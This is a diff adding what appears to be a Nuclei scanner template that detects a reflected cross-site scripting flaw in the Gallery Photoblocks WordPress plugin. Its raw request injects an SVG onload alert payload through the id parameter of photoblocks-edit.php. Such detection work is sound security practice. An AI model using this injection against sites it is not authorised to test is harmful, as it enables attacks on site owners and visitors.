@@ -1,0 +1,32 @@
+id: photoblocks-grid-gallery-xss
+info:
+  name: Gallery Photoblocks < 1.1.41 - Cross-Site Scripting
+  severity: medium
+  tags:
+  - wordpress
+  - wpscan
+  - photoblocks
+  - wp-plugin
+  - wp
+  - xss
+  - vuln
+requests:
+- raw:
+  - 'GET /wp-content/plugins/photoblocks-grid-gallery/admin/partials/photoblocks-edit.php?id=%22%3E%3Csvg/onload=alert(document.domain)%3E
+    HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains(content_type, "text/html")
+    - contains(body, "<svg/onload=alert(document.domain)>")
+    - contains(body, "PhotoBlocks")
+    condition: and
+fingerprint:
+  technologies:
+  - wordpress
